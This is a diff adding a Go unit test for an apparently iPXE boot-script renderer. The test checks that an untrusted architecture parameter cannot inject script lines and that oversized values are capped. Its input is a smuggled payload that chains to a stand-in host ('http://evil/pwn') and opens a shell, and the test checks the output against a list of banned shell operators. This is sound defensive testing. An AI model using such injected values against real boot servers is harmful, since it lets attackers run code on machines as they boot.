@@ -139,6 +139,28 @@ func TestRenderArchMissingNothingStaged(t *testing.T) {
 	}
 }
 
+func TestRenderArchMissingSanitizesInput(t *testing.T) {
+	// Untrusted ?arch= values containing newlines, semicolons, operators, or
+	// iPXE variable expansion must never inject extra script lines or commands.
+	got := RenderArchMissing("i386\nchain http://evil/pwn;shell && ${net0/mac}", []string{"x86_64"})
+	lines := strings.Split(got, "\n")
+	if len(lines) != 5 {
+		t.Fatalf("expected exactly 5 lines (no injected newline), got %d:\n%s", len(lines), got)
+	}
+	for _, bad := range []string{";", "&&", "||", "${", "\r"} {
+		if strings.Contains(lines[1], bad) {
+			t.Errorf("echo line retained unsafe token %q: %s", bad, lines[1])
+		}
+	}
+
+	// Oversized values are capped at maxDiagnosticArchLen.
+	longGot := RenderArchMissing(strings.Repeat("a", 200), []string{"x86_64"})
+	wantPrefix := `echo FastFarm: no bootable image for architecture "` + strings.Repeat("a", maxDiagnosticArchLen) + `"`
+	if !strings.Contains(longGot, wantPrefix) {
+		t.Errorf("oversized arch not capped to %d chars:\n%s", maxDiagnosticArchLen, longGot)
+	}
+}
+
 func TestRenderScriptDispatch(t *testing.T) {
 	disc := DiscoveryParams{BaseURL: "http://b:8080", KernelPath: "/d/k", InitrdPath: "/d/i"}
 	img := ImageParams{KernelURL: "http://b:8080/k", InitrdURL: "http://b:8080/i", RootfsURL: "http://b:8080/r"}
